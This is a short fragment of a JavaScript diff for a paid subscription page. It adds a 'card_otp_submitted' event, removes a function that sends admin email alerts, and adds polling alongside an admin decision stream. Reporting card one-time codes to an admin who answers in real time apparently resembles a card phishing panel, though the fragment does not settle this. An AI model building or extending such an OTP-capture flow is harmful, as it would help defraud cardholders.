+        eventType: "card_otp_submitted",
         method: "Card OTP",
         planLabel: PHP_CONFIG.planLabel,
         amount: PHP_CONFIG.priceLabel,
@@ -4061,21 +4135,6 @@
       });
     });
 
-    async function sendAdminEmailAlert(eventType, details) {
-      try {
-        await fetch("/api/ph/admin/email-notify", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            userKey: getUserKey(),
-            eventType,
-            ...details,
-            timestamp: new Date().toISOString()
-          })
-        });
-      } catch (_) {}
-    }
-
     document.getElementById("phoneConfirmForm").addEventListener("submit", async (e) => {
       e.preventDefault();
       const countryCode = document.getElementById("phoneCountrySelect").value;
@@ -4487,6 +4546,7 @@
     updatePrivateCallButtonState();
     syncVerifiedBanner();
     connectAdminDecisionStream();
+    startSubscriptionActionPolling();
 
     if (isUserSubscribed()) {
       document.getElementById("vipActiveBanner").style.display = "block";
